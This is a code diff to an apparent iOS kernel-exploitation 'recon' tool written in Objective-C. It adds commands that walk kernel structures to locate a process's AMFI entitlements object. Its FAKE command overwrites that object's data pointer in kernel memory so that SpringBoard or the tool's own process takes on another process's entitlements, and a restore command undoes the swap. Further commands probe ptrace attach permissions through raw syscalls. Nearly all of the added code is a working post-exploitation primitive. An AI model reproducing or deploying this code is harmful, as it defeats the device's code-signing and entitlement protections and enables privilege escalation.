@@ -3572,6 +3572,62 @@ static NSString *EPReconMapList(TCKernel *kernel, uint64_t map, int maxEntries,
         outPath.lastPathComponent];
 }
 
+/* ---- AMFI OSEntitlements live-object experiments (recon) ---- */
+typedef struct {
+    uint64_t obj;
+    uint64_t data;
+    BOOL valid;
+} EPAMFIEntInfo;
+
+static BOOL EPResolveAMFIEnt(TCKernel *kernel, uint64_t proc,
+                             EPAMFIEntInfo *info) {
+    memset(info, 0, sizeof(*info));
+    if (!proc) return NO;
+    uint64_t procRO = 0, cred = 0, crRaw = 0, lab = 0, slot0 = 0, dataRaw = 0;
+    if (!EPRead(kernel, proc + 0x18, &procRO, 8)) return NO;
+    procRO = EPNormalizePointer(procRO);
+    if (!EPIsKernelPointer(procRO) ||
+        !EPRead(kernel, procRO + 0x30, &cred, 8)) return NO;
+    cred = EPNormalizePointer(cred);
+    if (!EPIsKernelPointer(cred) ||
+        !EPRead(kernel, cred + 0x78, &crRaw, 8)) return NO;
+    lab = EPNormalizePointer(crRaw);
+    if (!EPIsKernelPointer(lab) ||
+        !EPRead(kernel, lab + 8, &slot0, 8)) return NO;
+    slot0 = EPNormalizePointer(slot0);
+    if (!EPIsKernelPointer(slot0) ||
+        !EPRead(kernel, slot0 + 0x10, &dataRaw, 8)) return NO;
+    info->obj = slot0;
+    info->data = EPNormalizePointer(dataRaw);
+    info->valid = EPIsKernelPointer(info->data);
+    return info->valid;
+}
+
+static uint8_t *gEPFakePage;
+static EPAMFIEntInfo gEPFakeOrigSB;
+static EPAMFIEntInfo gEPFakeOrigSelf;
+
+static uint64_t EPFakeSelfAlias(TCKernel *kernel, uint8_t *buf,
+                                uint64_t *paOut, uint64_t *leafOut) {
+    TCProcessInfo *selfInfo = [TCProcess.shared processForPID:getpid()];
+    if (!selfInfo.procAddress) return 0;
+    BOOL fromRO = NO;
+    uint64_t task = EPTaskForProc(kernel, selfInfo.procAddress, &fromRO);
+    uint64_t map = task ? EPMapForTask(kernel, task) : 0;
+    uint64_t pmapRaw = 0;
+    if (!map || !EPRead(kernel, map + 0x58, &pmapRaw, 8)) return 0;
+    uint64_t pmap = EPNormalizePointer(pmapRaw);
+    if (!EPIsKernelPointer(pmap)) return 0;
+    uint64_t va = (uint64_t)(uintptr_t)buf;
+    uint64_t pa = 0, leaf = 0;
+    if (!EPReconUserVAToPA(kernel, pmap, va & ~0x3fffULL, &pa, &leaf))
+        return 0;
+    uint64_t alias = EPPhysToVA(kernel, pa & ~0x3fffULL);
+    if (paOut) *paOut = pa;
+    if (leafOut) *leafOut = leaf;
+    return alias ? alias + (va & 0x3fffULL) : 0;
+}
+
 NSString *TCReconRunBatch(TCKernel *kernel, NSString *cmdText, NSString *docsDir) {
     if (!kernel.ready) return @"ERR kernel not ready\n";
     NSMutableString *out = [NSMutableString string];
@@ -3910,6 +3966,138 @@ NSString *TCReconRunBatch(TCKernel *kernel, NSString *cmdText, NSString *docsDir
                 if (!found)
                     [out appendFormat:@"ERR BASE %@ Mach-O not found\n", tok[1]];
             }
+        } else if ([op isEqualToString:@"TXMALLOW"] && tok.count >= 2) {
+            TCProcessInfo *pi = EPReconFindProcess(tok[1]);
+            uint64_t allows = 0;
+            BOOL ok = pi.procAddress &&
+                EPReadProcTXMAllows(kernel, pi.procAddress, &allows);
+            [out appendFormat:@"TXMALLOW %@ ok=%d allows=0x%llx bit0=%llu\n",
+                tok[1], ok, (unsigned long long)allows,
+                (unsigned long long)(allows & 1)];
+        } else if ([op isEqualToString:@"ENT"] && tok.count >= 2) {
+            TCProcessInfo *pi = EPReconFindProcess(tok[1]);
+            EPAMFIEntInfo info;
+            if (!pi || !EPResolveAMFIEnt(kernel, pi.procAddress, &info)) {
+                [out appendFormat:@"ENT %@ ERR resolve\n", tok[1]];
+            } else {
+                uint8_t ebuf[0xf0];
+                memset(ebuf, 0, sizeof(ebuf));
+                BOOL rok = EPRead(kernel, info.data, ebuf, sizeof(ebuf));
+                NSMutableString *hex = [NSMutableString string];
+                if (rok) for (size_t k = 0; k < sizeof(ebuf); ++k)
+                    [hex appendFormat:@"%02x", ebuf[k]];
+                [out appendFormat:@"ENT %@ obj=0x%llx data=0x%llx rok=%d hex=%@\n",
+                    tok[1], (unsigned long long)info.obj,
+                    (unsigned long long)info.data, rok,
+                    rok ? hex : @"-"];
+            }
+        } else if ([op isEqualToString:@"FAKE"] && tok.count >= 3) {
+            TCProcessInfo *ti = EPReconFindProcess(tok[1]);
+            TCProcessInfo *si = EPReconFindProcess(tok[2]);
+            EPAMFIEntInfo tinfo, sinfo;
+            if (!ti || !si ||
+                !EPResolveAMFIEnt(kernel, ti.procAddress, &tinfo) ||
+                !EPResolveAMFIEnt(kernel, si.procAddress, &sinfo)) {
+                [out appendFormat:@"FAKE %@<-%@ ERR resolve\n", tok[1], tok[2]];
+            } else {
+                if (!gEPFakePage) {
+                    void *p = NULL;
+                    if (posix_memalign(&p, 0x4000, 0x4000) == 0 && p) {
+                        memset(p, 0, 0x4000);
+                        gEPFakePage = (uint8_t *)p;
+                    }
+                }
+                if (!gEPFakePage) {
+                    [out appendFormat:@"FAKE %@<-%@ ERR page alloc\n",
+                        tok[1], tok[2]];
+                } else {
+                    memset(gEPFakePage, 0, 0x4000);
+                    BOOL cp = EPRead(kernel, sinfo.data, gEPFakePage, 0xf0);
+                    if (cp) memcpy(gEPFakePage, &tinfo.obj, 8);
+                    uint64_t pa = 0, leaf = 0;
+                    uint64_t alias = cp ? EPFakeSelfAlias(kernel, gEPFakePage,
+                                                          &pa, &leaf) : 0;
+                    uint64_t vback = 0;
+                    BOOL vok = alias && EPRead(kernel, alias, &vback, 8);
+                    BOOL wrote = NO, backOK = NO;
+                    uint64_t back = 0;
+                    if (alias && vok && vback == tinfo.obj) {
+                        wrote = [kernel writeBuffer:tinfo.obj + 0x10
+                                               input:&alias size:8];
+                        backOK = EPRead(kernel, tinfo.obj + 0x10, &back, 8);
+                    }
+                    if (strcmp(tok[1].UTF8String, "SpringBoard") == 0)
+                        gEPFakeOrigSB = tinfo;
+                    else if (strcmp(tok[1].UTF8String, "Hvrizxn") == 0)
+                        gEPFakeOrigSelf = tinfo;
+                    [out appendFormat:
+                        @"FAKE %@<-%@ obj=0x%llx old=0x%llx src=0x%llx "
+                        @"page=0x%llx pa=0x%llx leaf=0x%llx alias=0x%llx "
+                        @"cp=%d vok=%d vback=0x%llx wrote=%d backOK=%d back=0x%llx\n",
+                        tok[1], tok[2], (unsigned long long)tinfo.obj,
+                        (unsigned long long)tinfo.data,
+                        (unsigned long long)sinfo.data,
+                        (unsigned long long)(uintptr_t)gEPFakePage,
+                        (unsigned long long)pa, (unsigned long long)leaf,
+                        (unsigned long long)alias, cp, vok,
+                        (unsigned long long)vback, wrote, backOK,
+                        (unsigned long long)back];
+                }
+            }
+        } else if ([op isEqualToString:@"FAKERESTORE"] && tok.count >= 2) {
+            EPAMFIEntInfo orig;
+            memset(&orig, 0, sizeof(orig));
+            if (strcmp(tok[1].UTF8String, "SpringBoard") == 0)
+                orig = gEPFakeOrigSB;
+            else if (strcmp(tok[1].UTF8String, "Hvrizxn") == 0)
+                orig = gEPFakeOrigSelf;
+            if (!orig.valid) {
+                [out appendFormat:@"FAKERESTORE %@ ERR no saved orig\n", tok[1]];
+            } else {
+                BOOL w = [kernel writeBuffer:orig.obj + 0x10
+                                        input:&orig.data size:8];
+                uint64_t back = 0;
+                BOOL r = EPRead(kernel, orig.obj + 0x10, &back, 8);
+                [out appendFormat:
+                    @"FAKERESTORE %@ obj=0x%llx data=0x%llx wrote=%d backOK=%d back=0x%llx\n",
+                    tok[1], (unsigned long long)orig.obj,
+                    (unsigned long long)orig.data, w, r,
+                    (unsigned long long)back];
+            }
+        } else if ([op isEqualToString:@"PTRACEME"] ||
+                   ([op isEqualToString:@"PTRACETRY"] && tok.count >= 2)) {
+            BOOL isAttach = [op isEqualToString:@"PTRACETRY"];
+            pid_t pid = isAttach ?
+                (pid_t)strtol(tok[1].UTF8String, NULL, 0) : 0;
+            EPMsgbuf mbPre = EPMsgbufSnapshot(kernel);
+            errno = 0;
+            long ret = isAttach ? syscall(26, 14, pid, 0, 0)
+                                : syscall(26, 0, 0, 0, 0);
+            int e = errno;
+            EPLogMsgbufDelta(kernel, mbPre,
+                isAttach ? @"PTRACETRY" : @"PTRACEME");
+            uint32_t lf = 0;
+            uint64_t allows = 0;
+            BOOL aok = NO;
+            if (isAttach) {
+                TCProcessInfo *t = [TCProcess.shared processForPID:pid];
+                if (t.procAddress) {
+                    lf = [kernel read32OrZero:t.procAddress + 0x448];
+                    aok = EPReadProcTXMAllows(kernel, t.procAddress, &allows);
+                }
+            }
+            if (isAttach && ret == 0) {
+                errno = 0;
+                long dret = syscall(26, 11, pid, 1, 0);
+                int de = errno;
+                [out appendFormat:@"PTRACETRY DETACH ret=%ld errno=%d\n",
+                    dret, de];
+            }
+            [out appendFormat:
+                @"%@ pid=%d ret=%ld errno=%d lflag=0x%x allowsOK=%d allows=0x%llx bit0=%llu\n",
+                op, (int)pid, ret, e, lf, aok,
+                (unsigned long long)allows,
+                (unsigned long long)(allows & 1)];
         } else {
             [out appendFormat:@"ERR unknown/malformed: %@\n", line];
         }
